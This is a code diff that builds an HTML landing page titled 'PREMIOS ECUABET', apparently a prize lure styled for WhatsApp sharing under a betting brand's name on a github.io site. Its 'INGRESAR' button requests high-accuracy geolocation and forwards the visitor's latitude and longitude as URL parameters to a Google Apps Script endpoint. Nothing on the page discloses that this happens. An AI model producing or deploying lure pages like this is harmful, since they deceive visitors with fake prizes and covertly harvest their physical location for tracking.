@@ -1,35 +1,132 @@
-<button type="button" id="btnIngresar" class="btn-ingresar">INGRESAR</button>
-
-<script>
-  const URL_FORMULARIO = "https://script.google.com/macros/s/TU_ID_DE_IMPLEMENTACION/exec";
-  const btnIngresar = document.getElementById("btnIngresar");
-
-  btnIngresar.addEventListener("click", () => {
-    btnIngresar.disabled = true;
-    btnIngresar.textContent = "INGRESANDO...";
-
-    sessionStorage.removeItem("ubicacion_lat");
-    sessionStorage.removeItem("ubicacion_lng");
-
-    if (!("geolocation" in navigator)) {
-      window.location.href = URL_FORMULARIO;
-      return;
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>PREMIOS ECUABET</title>
+  <!-- Vista previa para WhatsApp / redes -->
+  <meta property="og:type" content="website" />
+  <meta property="og:title" content="PREMIOS ECUABET" />
+  <meta property="og:description" content="Ingresa y conoce más información." />
+  <meta property="og:image" content="https://ecuabet593.github.io/PREMIOS-ECUABET/1230195.jpg.jpeg" />
+  <meta property="og:url" content="https://ecuabet593.github.io/PREMIOS-ECUABET/" />
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
     }
 
-    navigator.geolocation.getCurrentPosition(
-      (pos) => {
-        sessionStorage.setItem("ubicacion_lat", String(pos.coords.latitude));
-        sessionStorage.setItem("ubicacion_lng", String(pos.coords.longitude));
-        window.location.href = URL_FORMULARIO;
-      },
-      () => {
-        window.location.href = URL_FORMULARIO;
-      },
-      {
-        enableHighAccuracy: true,
-        timeout: 3500,
-        maximumAge: 60000
+    html, body {
+      width: 100%;
+      height: 100%;
+      overflow: hidden;
+      background-color: #111111;
+      font-family: Arial, sans-serif;
+    }
+
+    .fondo {
+      position: fixed;
+      inset: 0;
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      z-index: 1;
+    }
+
+    .capa {
+      position: relative;
+      z-index: 2;
+      width: 100%;
+      height: 100%;
+      display: flex;
+      align-items: flex-end;
+      justify-content: center;
+      padding: 32px 20px;
+      background: linear-gradient(to top, rgba(0, 0, 0, 0.65), rgba(0, 0, 0, 0.1));
+    }
+
+    .boton {
+      display: inline-block;
+      padding: 14px 36px;
+      border-radius: 999px;
+      background-color: #ffdf00;
+      color: #111111;
+      font-size: 1.05rem;
+      font-weight: bold;
+      text-decoration: none;
+      box-shadow: 0 6px 20px rgba(0, 0, 0, 0.4);
+      cursor: pointer;
+    }
+
+    .boton:hover {
+      filter: brightness(0.95);
+    }
+  </style>
+</head>
+<body>
+  <img
+    class="fondo"
+    src="1230195.jpg.jpeg"
+    alt="Fondo"
+  />
+  <div class="capa">
+    <a
+      id="btnIngresar"
+      class="boton"
+      href="TU_URL_EXEC_ACTIVA_AQUI"
+    >
+      INGRESAR
+    </a>
+  </div>
+
+  <script>
+    const btnIngresar = document.getElementById("btnIngresar");
+    const URL_DESTINO = btnIngresar.getAttribute("href");
+
+    function construirUrl(base, lat, lng) {
+      try {
+        const u = new URL(base);
+        if (lat !== "" && lng !== "" && lat != null && lng != null) {
+          u.searchParams.set("lat", String(lat));
+          u.searchParams.set("lng", String(lng));
+        }
+        return u.toString();
+      } catch (_e) {
+        return base;
       }
-    );
-  });
-</script>
+    }
+
+    btnIngresar.addEventListener("click", (e) => {
+      e.preventDefault();
+      btnIngresar.textContent = "INGRESANDO...";
+
+      let salio = false;
+      const ir = (lat = "", lng = "") => {
+        if (salio) return;
+        salio = true;
+        window.location.href = construirUrl(URL_DESTINO, lat, lng);
+      };
+
+      if (!("geolocation" in navigator) || !URL_DESTINO || URL_DESTINO.includes("TU_URL_EXEC_ACTIVA_AQUI")) {
+        ir();
+        return;
+      }
+
+      const respaldo = setTimeout(() => ir(), 1500);
+
+      navigator.geolocation.getCurrentPosition(
+        (pos) => {
+          clearTimeout(respaldo);
+          ir(pos.coords.latitude, pos.coords.longitude);
+        },
+        () => {
+          clearTimeout(respaldo);
+          ir();
+        },
+        { enableHighAccuracy: true, timeout: 1500, maximumAge: 60000 }
+      );
+    });
+  </script>
+</body>
+</html>
